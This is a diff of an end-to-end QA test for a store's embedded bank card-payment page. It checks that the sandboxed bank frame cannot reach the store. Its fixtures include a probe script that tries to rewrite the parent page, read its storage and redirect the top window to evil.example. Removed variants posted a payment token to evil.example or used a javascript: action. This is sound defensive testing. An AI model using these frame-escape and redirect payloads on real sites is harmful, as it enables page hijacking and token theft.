@@ -77,6 +77,7 @@ assert.ok(!builtCode.includes('comanda-digital-ac1ec'), 'The QA build must not c
 const STORE_ORIGIN = 'https://tienda.sanmartinsr.com';
 const BAC_API = `${STORE_ORIGIN}/.netlify/functions/bac-payment`;
 const BAC_RESPONSE = `${STORE_ORIGIN}/.netlify/functions/bac-payment-response`;
+const BAC_FRAME = `${STORE_ORIGIN}/.netlify/functions/bac-hosted-frame`;
 const STAFF_ORIGIN = 'https://admintv.sanmartinsr.com';
 const STAFF_BAC_API = `${STAFF_ORIGIN}/.netlify/functions/bac-payment`;
 const STAFF_SECURITY_API = `${STAFF_ORIGIN}/.netlify/functions/staff-security`;
@@ -88,35 +89,48 @@ const escapeAttribute = (value) => String(value).replace(/&/g, '&amp;').replace(
 const CARD = { number: '4111 1111 1111 1111', expiry: '12/30', cvv: '972' };
 const BANK_EXTRAS = { PanToken: 'qa-pan-token-5f2c9a', MaskedPan: '411111******1111', CardholderName: 'ANA TARJETA QA' };
 const CAVV = 'qa-cavv-AAABBBCCC';
-// RedirectData: like Powertranz's, a form that opens its hosted page, on its
-// own origin, inside the store's iframe. The store reads the form and submits
-// its own copy, whatever submits it here (a script, or an onload). The other
-// variants are answers the store must refuse.
+// RedirectData: like Powertranz's, a page of its own that has to run. Its
+// script (or an onload) fills in the browser's details and opens the hosted
+// page on Powertranz's origin. Copied and submitted without running it, the
+// hosted page answers "Invalid transaction" at once, as staging did.
+// 'probe' tries to reach the store from there: it must not.
 let redirectVariant = 'script';
 const hostedPage = (request, spiToken) => {
   const action = `${fake.origin}/hpp/${encodeURIComponent(spiToken)}`;
-  const field = `<input type="hidden" name="SpiToken" value="${escapeAttribute(spiToken)}">`;
+  const fields = `<input type="hidden" name="SpiToken" value="${escapeAttribute(spiToken)}"><input type="hidden" name="BrowserInfo" value="">`;
+  const fill = "document.querySelector('[name=BrowserInfo]').value = JSON.stringify({ lang: navigator.language, width: screen.width, tz: new Date().getTimezoneOffset() });";
   return {
     script: `<!doctype html><html><body>
-<form id="ptz" method="post" action="${action}">${field}</form>
-<script>document.getElementById('ptz').submit();</script></body></html>`,
-    onload: `<!doctype html><html><body onload="document.forms[0].submit()">
-<form method="POST" action="${action}">${field}<input type="submit" value="Continuar"></form></body></html>`,
-    elsewhere: `<!doctype html><html><body>
-<form id="ptz" method="post" action="https://evil.example/hpp/${encodeURIComponent(spiToken)}">${field}</form>
-<script>document.getElementById('ptz').submit();</script></body></html>`,
-    javascript: `<!doctype html><html><body>
-<form id="ptz" method="post" action="javascript:parent.document.body.innerHTML='tomada'">${field}</form>
-<script>document.getElementById('ptz').submit();</script></body></html>`,
-    noform: `<!doctype html><html><body><p>Redirigiendo…</p>
-<script>location.href = 'https://evil.example/hpp';</script></body></html>`,
+<form id="ptz" method="post" action="${action}">${fields}</form>
+<script>${fill} document.getElementById('ptz').submit();</script></body></html>`,
+    onload: `<!doctype html><html><body onload="${escapeAttribute(fill)} document.forms[0].submit()">
+<form method="POST" action="${action}">${fields}<input type="submit" value="Continuar"></form></body></html>`,
+    probe: `<!doctype html><html><body><p>Prueba de aislamiento</p>
+<script>
+var result = { ran: true, origin: String(self.origin) };
+try { parent.document.body.innerHTML = 'tomada'; result.storePage = 'reached'; } catch (e) { result.storePage = 'blocked'; }
+try { result.storeStorage = 'reached ' + parent.localStorage.length; } catch (e) { result.storeStorage = 'blocked'; }
+try { localStorage.setItem('qa', '1'); result.storage = 'reached'; } catch (e) { result.storage = 'blocked'; }
+try { indexedDB.open('firebaseLocalStorageDb'); result.indexedDb = 'reached'; } catch (e) { result.indexedDb = 'blocked'; }
+try { top.location.href = 'https://evil.example/tomada'; } catch (e) {}
+parent.postMessage({ source: 'qa-probe', result: result }, '*');
+</script></body></html>`,
   }[redirectVariant];
 };
 // Powertranz's hosted page: the card form, then our response page in a frame
 // of its own. The card fields have no name: they never leave the bank's page.
-const gatewayPage = ({ token, transaction }) => {
+const gatewayPage = ({ token, transaction, fields = {} }) => {
   if (token === 'frame-check') return `<!doctype html><html><body><iframe title="Respuesta" src="${BAC_RESPONSE}"></iframe></body></html>`;
   if (!transaction) return null;
+  if (!fields.BrowserInfo) {
+    // What staging did when the store submitted a copy of the form: no card
+    // page, "Invalid transaction" straight to our response page.
+    const invalid = { SpiToken: token, TransactionIdentifier: transaction.id, OrderIdentifier: transaction.orderId, IsoResponseCode: '12', ResponseMessage: 'Invalid transaction' };
+    return `<!doctype html><html><body><form id="answer" method="post" action="${escapeAttribute(transaction.responseUrl)}">
+<input type="hidden" name="SpiToken" value="${escapeAttribute(token)}">
+<input type="hidden" name="Response" value="${escapeAttribute(JSON.stringify(invalid))}"></form>
+<script>document.getElementById('answer').submit();</script></body></html>`;
+  }
   const response = {
     SpiToken: token, TransactionIdentifier: transaction.id, OrderIdentifier: transaction.orderId, IsoResponseCode: '3D0',
     RiskManagement: { ThreeDSecure: { AuthenticationStatus: 'Y', Eci: '05', Cavv: CAVV } }, CardBrand: 'Visa', ...BANK_EXTRAS,
@@ -165,6 +179,7 @@ const db = getDatabase(app);
 // Imported after the default app exists: the functions reuse it.
 const { handler: bacHandler } = await import('../netlify/functions/bac-payment.mjs');
 const { handler: responseHandler } = await import('../netlify/functions/bac-payment-response.mjs');
+const { handler: frameHandler } = await import('../netlify/functions/bac-hosted-frame.mjs');
 const { handler: cspReportHandler } = await import('../netlify/functions/csp-report.mjs');
 
 // ---------- Fake data ----------
@@ -235,7 +250,6 @@ const QA_CSP = () => buildContentSecurityPolicy({
   extra: {
     'connect-src': ['http://127.0.0.1:19370', 'http://127.0.0.1:19371', 'ws://127.0.0.1:19371'],
     'frame-src': [fake.origin],
-    'form-action': [fake.origin],
   },
 });
 let cspReportsReceived = 0;
@@ -285,6 +299,8 @@ const results = [];
 // report can be lost when a test closes its window.
 const cspEvents = [];
 let bacCalls = [];
+let frameCalls = 0;
+let answerTamper = '';
 
 const VIEWPORTS = {
   phone: { viewport: { width: 390, height: 844 }, isMobile: true, hasTouch: true },
@@ -313,8 +329,32 @@ async function openContext(browser, label, kind = 'phone') {
         },
         body,
       });
+      // An answer changed on the way (only where a step asks for it).
+      let answer = response.body || '';
+      if (answerTamper && response.statusCode === 200 && JSON.parse(body).action === 'start') {
+        const data = JSON.parse(answer);
+        if (answerTamper === 'no-ticket') delete data.frameTicket;
+        if (answerTamper === 'changed') data.redirectData = data.redirectData.replace('<body>', '<body><p>Cambiada</p>');
+        answer = JSON.stringify(data);
+      }
       // Staff calls answer only the AdminTV origin; the QA page is local.
-      return route.fulfill({ status: response.statusCode, headers: { ...CORS, 'Content-Type': 'application/json' }, body: response.body || '' });
+      return route.fulfill({ status: response.statusCode, headers: { ...CORS, 'Content-Type': 'application/json' }, body: answer });
+    }
+    if (target === BAC_FRAME) {
+      // The card frame opens Powertranz's answer here: the real function.
+      frameCalls += 1;
+      const response = await frameHandler({
+        httpMethod: request.method(),
+        headers: { 'content-type': request.headers()['content-type'] || '', 'sec-fetch-dest': request.headers()['sec-fetch-dest'] || '' },
+        body: request.postData() || '',
+      });
+      // Like the response page: the local QA store may frame it, and the page
+      // may post to the local simulated Powertranz (http). Nothing else changes.
+      const headers = { ...response.headers };
+      headers['Content-Security-Policy'] = headers['Content-Security-Policy']
+        .replace('frame-ancestors', `frame-ancestors ${BASE}`)
+        .replace('form-action https:', `form-action https: ${fake.origin}`);
+      return route.fulfill({ status: response.statusCode, headers, body: response.body });
     }
     if (target === STAFF_SECURITY_API) {
       // The cancel PIN (staff-security has its own tests): a fixed QA PIN.
@@ -352,6 +392,10 @@ async function openContext(browser, label, kind = 'phone') {
     return route.abort();
   });
   await context.addInitScript(() => {
+    window.qaProbe = [];
+    window.addEventListener('message', (event) => {
+      if (event.data && event.data.source === 'qa-probe') window.qaProbe.push(event.data.result);
+    });
     document.addEventListener('securitypolicyviolation', (event) => {
       const strip = (value) => String(value || '').split(/[?#]/)[0];
       console.warn(`CSPV ${JSON.stringify({ directive: event.effectiveDirective, blocked: strip(event.blockedURI), page: strip(event.documentURI) })}`);
@@ -529,7 +573,11 @@ const frameCheckPage = () => `<!doctype html><html><body>
 });</script>
 <iframe class="bac-frame" title="Banco" sandbox="${BAC_FRAME_SANDBOX}" src="${fake.origin}/hpp/frame-check"></iframe></body></html>`;
 const server = await serve(DIST, PORT, { '/__qa/frame-check': frameCheckPage });
-const browser = await chromium.launch();
+// The card frame first opens bac-hosted-frame on the store's https domain,
+// which then posts to the simulated Powertranz on 127.0.0.1. Chromium blocks a
+// public page from reaching a local address (Local Network Access); the real
+// Powertranz is public, so that check is turned off for this local stand-in only.
+const browser = await chromium.launch({ args: ['--disable-features=LocalNetworkAccessChecks'] });
 try {
   await ensureUser();
 
@@ -742,8 +790,9 @@ try {
   }
 
   // ---------------------------------------------------------------------
-  // An answer from the bank that does not open Powertranz's page opens nothing:
-  // a form to another site, a javascript: address, or no form at all.
+  // The bank's page runs isolated: it cannot reach the store. An answer
+  // without its ticket opens nothing, and one changed on the way is refused by
+  // our page; neither reaches Powertranz.
   // ---------------------------------------------------------------------
   {
     startFlow();
@@ -754,28 +803,52 @@ try {
     const elsewhere = [];
     page.on('request', (request) => { if (/evil\.example/.test(request.url())) elsewhere.push(request.url()); });
     try {
-      await step('a bank answer that does not open Powertranz opens nothing', async () => {
+      await step('the bank page runs in an origin of its own: it cannot reach the store', async () => {
         await signIn(page);
+        redirectVariant = 'probe';
         const card = await openOrder(page, 'GR-705');
-        for (const [index, variant] of ['elsewhere', 'javascript', 'noform'].entries()) {
-          redirectVariant = variant;
-          if (index === 0) await card.getByRole('button', { name: 'Pagar con tarjeta' }).click();
-          else await bacSheet(page).getByRole('button', { name: 'Intentar de nuevo' }).click();
-          await expectText(bacSheet(page), 'No pudimos abrir la página de pago de BAC');
-          assert.equal(await page.locator('.bac-frame, .bac-hosted-form').count(), 0, `${variant}: no frame and no form`);
-          assert.ok(!(await page.content()).includes('tomada'), `${variant}: the store page is intact`);
-        }
+        const storeUrl = page.url();
+        await card.getByRole('button', { name: 'Pagar con tarjeta' }).click();
+        await page.waitForFunction(() => window.qaProbe.length > 0, null, { timeout: 15000 });
+        const [result] = await page.evaluate(() => window.qaProbe);
+        assert.deepEqual(result, {
+          ran: true, origin: 'null', storePage: 'blocked', storeStorage: 'blocked', storage: 'blocked', indexedDb: 'blocked',
+        }, 'its scripts run, apart from the store');
+        await page.waitForTimeout(500);
+        assert.equal(page.url(), storeUrl, 'it cannot move the store window');
+        // (The hidden form holds the answer's text; the page itself must be untouched.)
+        assert.notEqual(await page.evaluate(() => document.body.innerHTML), 'tomada', 'the store page is intact');
+        await bacSheet(page).getByText('Reserva en tu tarjeta').waitFor();
         assert.deepEqual(elsewhere, [], 'nothing was sent to another site');
+        await shot(page, 'odd-answer-probe');
+      }, page);
+      await step('an answer without its ticket opens nothing; a changed one is refused', async () => {
+        redirectVariant = 'script';
+        answerTamper = 'no-ticket';
+        const card = await openOrder(page, 'GR-705');
+        await card.getByRole('button', { name: 'Pagar con tarjeta' }).click();
+        await expectText(bacSheet(page), 'No pudimos abrir la página de pago de BAC');
+        assert.equal(await page.locator('.bac-frame, .bac-hosted-form').count(), 0, 'no frame and no form');
+        const gatewayVisits = fake.calls.filter((call) => call.path.startsWith('/hpp/')).length;
+        const framesBefore = frameCalls;
+        answerTamper = 'changed';
+        await bacSheet(page).getByRole('button', { name: 'Intentar de nuevo' }).click();
+        await page.frameLocator('.bac-frame').getByText('Esta página de pago ya no es válida').waitFor({ timeout: 15000 });
+        assert.equal(frameCalls, framesBefore + 1, 'our page was asked once');
+        assert.equal(fake.calls.filter((call) => call.path.startsWith('/hpp/')).length, gatewayVisits, 'Powertranz was not opened');
+        assert.equal(await page.frameLocator('.bac-frame').getByText('Cambiada').count(), 0, 'the changed answer is not shown');
         await shot(page, 'odd-answer-refused');
       }, page);
       await step('trying again with a good answer opens the bank page', async () => {
-        redirectVariant = 'script';
-        await bacSheet(page).getByRole('button', { name: 'Intentar de nuevo' }).click();
+        answerTamper = '';
+        const card = await openOrder(page, 'GR-705');
+        await card.getByRole('button', { name: 'Pagar con tarjeta' }).click();
         await page.frameLocator('.bac-frame').getByRole('button', { name: 'Pagar' }).waitFor({ timeout: 15000 });
         assert.equal(await page.locator('.bac-frame').count(), 1, 'one frame');
       }, page);
     } finally {
       redirectVariant = 'script';
+      answerTamper = '';
       await context.close();
       await db.ref(`orders/${ODD}`).remove();
       await db.ref(`storePayments/bac/${ODD}`).remove();
